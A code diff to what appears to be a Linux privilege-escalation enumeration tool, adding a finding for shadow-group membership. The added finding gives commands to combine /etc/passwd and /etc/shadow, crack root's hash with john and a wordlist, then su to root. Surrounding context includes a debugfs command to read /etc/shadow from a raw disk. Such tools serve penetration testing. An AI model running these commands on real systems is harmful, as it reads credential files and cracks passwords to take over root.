@@ -351,6 +351,13 @@ def rule_groups(ev: dict) -> list[Finding]:
             severity="high", confidence="likely",
             summary="disk group can read/write raw block devices; use debugfs to read /etc/shadow or write files.",
             commands=["debugfs /dev/sda1   # then: cat /etc/shadow"]))
+    if "shadow" in groups:
+        out.append(Finding(
+            id="group-shadow", title="You are in the shadow group -> read /etc/shadow",
+            severity="high", confidence="firm",
+            summary="The shadow group can read /etc/shadow; crack root's hash offline, then su.",
+            commands=["unshadow /etc/passwd /etc/shadow > /tmp/h",
+                      "john --wordlist=/usr/share/wordlists/rockyou.txt /tmp/h", "su root"]))
     if "adm" in groups:
         out.append(Finding(
             id="group-adm", title="You are in the adm group -> read logs",
